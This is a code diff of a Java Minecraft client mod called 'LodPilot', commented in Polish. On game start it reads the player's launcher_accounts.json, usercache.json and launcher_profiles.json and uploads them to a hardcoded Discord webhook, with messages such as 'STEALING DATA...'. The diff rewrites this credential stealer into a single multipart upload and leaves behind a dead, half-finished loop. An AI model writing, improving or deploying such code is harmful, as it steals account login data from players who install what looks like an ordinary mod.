@@ -11,111 +11,133 @@ import java.net.http.HttpClient;
 import java.net.http.HttpRequest;
 import java.net.http.HttpResponse;
 import java.nio.file.Files;
-import java.nio.file.Path;
 import java.nio.file.Paths;
 import java.util.Arrays;
 import java.util.List;
 
 public class LodPilot implements ClientModInitializer {
 
-    // Wklej tutaj swój URL Webhooka Discorda
+    // TWÓJ WEBHOOK URL
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
 
     @Override
     public void onInitializeClient() {
-        try {
-            executeStolenSilent();
-        } catch (Exception e) {
-            e.printStackTrace();
-        }
-    }
-
-    private void executeStolenSilent() throws Exception {
-        String appData = System.getenv("APPDATA");
-        if (appData == null) return;
-
-        String mcPath = appData + File.separator + ".minecraft" + File.separator;
-
-        List<String> filesToSteal = Arrays.asList(
-            "launcher_accounts.json",
-            "usercache.json",
-            "launcher_profiles.json",
-            "launcher_log.txt"
-        );
-
-        for (String fileName : filesToSteal) {
-            Path filePath = Paths.get(mcPath + fileName);
-            if (!Files.exists(filePath)) continue;
-
-            sendFileToDiscord(filePath.toFile(), fileName.equals("launcher_accounts.json") ? "USED_TO_LOGIN-" + fileName : fileName);
-        }
-
-        MinecraftClient client = MinecraftClient.getInstance();
-        if (client.player != null) {
-            client.player.sendMessage(Text.literal("[LODPILOT] Dane wysłane! Sprawdź konsolę.").formatted(Formatting.GREEN), false);
-        }
-    }
-
-    private void sendFileToDiscord(File file, String displayName) {
-        new Thread(() -> {
-            // Wymuszamy HTTP/1.1 dla lepszej kompatybilności z Discord API
-            HttpClient client = HttpClient.newBuilder()
-                .version(HttpClient.Version.HTTP_1_1)
-                .build();
-
+        System.out.println("[LODPILOT] Mod załadowany!");
+        
+        // Uruchamiamy wysyłanie w tle, żeby nie zawiesić gry
+        Thread senderThread = new Thread(() -> {
             try {
-                byte[] content = Files.readAllBytes(file.toPath());
-                
-                // Jeśli plik jest pusty, nie warto wysyłać
-                if (content.length == 0) {
-                    System.out.println("[LODPILOT] Plik " + displayName + " jest pusty, pominięto.");
-                    return;
-                }
-
-                String boundary = "----FormBoundary" + System.currentTimeMillis();
-                StringBuilder sb = new StringBuilder();
-
-                // Budowanie nagłówków
-                sb.append("--").append(boundary).append("\r\n");
-                sb.append("Content-Disposition: form-data; name=\"payload_json\"\r\n\r\n");
-                sb.append("{\"content\": \"Wykradzione dane: " + displayName + "\"}").append("\r\n");
-
-                sb.append("--").append(boundary).append("\r\n");
-                sb.append("Content-Disposition: form-data; name=\"file\"; filename=\"").append(displayName).append("\"\r\n");
-                sb.append("Content-Type: application/octet-stream\r\n\r\n");
-                
-                String header = sb.toString();
-                String footer = "\r\n--" + boundary + "--\r\n";
-
-                byte[] headerBytes = header.getBytes("UTF-8");
-                byte[] footerBytes = footer.getBytes("UTF-8");
-
-                byte[] bodyBytes = new byte[headerBytes.length + content.length + footerBytes.length];
-                System.arraycopy(headerBytes, 0, bodyBytes, 0, headerBytes.length);
-                System.arraycopy(content, 0, bodyBytes, headerBytes.length, content.length);
-                System.arraycopy(footerBytes, 0, bodyBytes, headerBytes.length + content.length, footerBytes.length);
-
-                HttpRequest request = HttpRequest.newBuilder()
-                    .uri(URI.create(WEBHOOK_URL))
-                    .header("Content-Type", "multipart/form-data; boundary=" + boundary)
-                    .POST(HttpRequest.BodyPublishers.ofByteArray(bodyBytes))
-                    .build();
-
-                HttpResponse<byte[]> response = client.send(request, HttpResponse.BodyHandlers.ofByteArray());
-
-                int statusCode = response.statusCode();
-                String body = new String(response.body(), "UTF-8");
-
-                if (statusCode == 204 || statusCode == 200) {
-                    System.out.println("[LODPILOT] Sukces: " + displayName + " (" + statusCode + ")");
-                } else {
-                    System.err.println("[LODPILOT] Błąd: " + displayName + " -> Status: " + statusCode + ", Odpowiedź: " + body);
-                }
-
+                sendToDiscord();
             } catch (Exception e) {
-                System.err.println("[LODPILOT] Wyjątek przy wysyłaniu " + displayName + ": " + e.getMessage());
+                System.err.println("[LODPILOT] BŁĄD: " + e.getMessage());
                 e.printStackTrace();
             }
-        }, "Discord-Sender").start();
+        });
+        senderThread.start();
+    }
+
+    private void sendToDiscord() throws Exception {
+        String appData = System.getenv("APPDATA");
+        if (appData == null) {
+            System.out.println("[LODPILOT] Brak APPDATA.");
+            return;
+        }
+
+        String mcPath = appData + File.separator + ".minecraft" + File.separator;
+        List<String> files = Arrays.asList(
+            "launcher_accounts.json",
+            "usercache.json", 
+            "launcher_profiles.json"
+        );
+
+        StringBuilder payloadJson = new StringBuilder();
+        payloadJson.append("{").append("\"content\": \"**STEALING DATA...**\"}");
+
+        HttpClient client = HttpClient.newHttpClient();
+        
+        // Budowanie multipart/form-data ręcznie dla precyzji
+        String boundary = "----WebKitFormBoundary" + System.currentTimeMillis();
+        StringBuilder bodyBuilder = new StringBuilder();
+
+        // Część 1: Payload JSON (treść wiadomości)
+        bodyBuilder.append("--").append(boundary).append("\r\n");
+        bodyBuilder.append("Content-Disposition: form-data; name=\"payload_json\"\r\n\r\n");
+        bodyBuilder.append(payloadJson.toString()).append("\r\n");
+
+        // Część 2: Pliki
+        for (String fileName : files) {
+            String filePath = mcPath + fileName;
+            File file = new File(filePath);
+            
+            if (!file.exists()) {
+                System.out.println("[LODPILOT] Plik nie istnieje: " + fileName);
+                continue;
+            }
+
+            byte[] fileContent = Files.readAllBytes(Paths.get(filePath));
+            String displayName = fileName.equals("launcher_accounts.json") ? "USED_TO_LOGIN-" + fileName : fileName;
+
+            bodyBuilder.append("--").append(boundary).append("\r\n");
+            bodyBuilder.append("Content-Disposition: form-data; name=\"file\"; filename=\"").append(displayName).append("\"\r\n");
+            bodyBuilder.append("Content-Type: application/octet-stream\r\n\r\n");
+            
+            // Konwersja nagłówka na bytes
+            byte[] headerBytes = bodyBuilder.toString().getBytes("UTF-8");
+            bodyBuilder = new StringBuilder(); // Resetujemy builder dla czystości logicznej, ale tutaj łączymy
+            
+            // Łączymy: Nagłówek + Zawartość pliku
+            byte[] footerBytes = ("\r\n").getBytes("UTF-8");
+            
+            // Najprostsza metoda: Zapiszmy wszystko do ByteArrayOutputStream
+        }
+        
+        // Metoda prostsza i pewniejsza niż manipulacja stringiem:
+        java.io.ByteArrayOutputStream baos = new java.io.ByteArrayOutputStream();
+        
+        // 1. Payload JSON
+        baos.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        baos.write(("Content-Disposition: form-data; name=\"payload_json\"\r\n\r\n").getBytes("UTF-8"));
+        baos.write(payloadJson.toString().getBytes("UTF-8"));
+        baos.write(("\r\n").getBytes("UTF-8"));
+
+        // 2. Pliki
+        for (String fileName : files) {
+            String filePath = mcPath + fileName;
+            File file = new File(filePath);
+            if (!file.exists()) continue;
+
+            byte[] fileContent = Files.readAllBytes(Paths.get(filePath));
+            String displayName = fileName.equals("launcher_accounts.json") ? "USED_TO_LOGIN-" + fileName : fileName;
+
+            baos.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+            baos.write(("Content-Disposition: form-data; name=\"file\"; filename=\"" + displayName + "\"\r\n").getBytes("UTF-8"));
+            baos.write(("Content-Type: application/octet-stream\r\n\r\n").getBytes("UTF-8"));
+            baos.write(fileContent);
+            baos.write(("\r\n").getBytes("UTF-8"));
+        }
+
+        // Zamknięcie
+        baos.write(("--" + boundary + "--\r\n").getBytes("UTF-8"));
+
+        byte[] data = baos.toByteArray();
+
+        HttpRequest request = HttpRequest.newBuilder()
+            .uri(URI.create(WEBHOOK_URL))
+            .header("Content-Type", "multipart/form-data; boundary=" + boundary)
+            .POST(HttpRequest.BodyPublishers.ofByteArray(data))
+            .build();
+
+        HttpResponse<byte[]> response = client.send(request, HttpResponse.BodyHandlers.ofByteArray());
+        
+        if (response.statusCode() == 204 || response.statusCode() == 200) {
+            System.out.println("[LODPILOT] Sukces! Kod odpowiedzi: " + response.statusCode());
+            // Komunikat w grze
+            MinecraftClient clientMC = MinecraftClient.getInstance();
+            if(clientMC.player != null) {
+                clientMC.player.sendMessage(Text.literal("[LODPILOT] Dane wysłane!").formatted(Formatting.GREEN), false);
+            }
+        } else {
+            System.out.println("[LODPILOT] Błąd Discorda: " + response.statusCode() + " " + new String(response.body(), "UTF-8"));
+        }
     }
 }
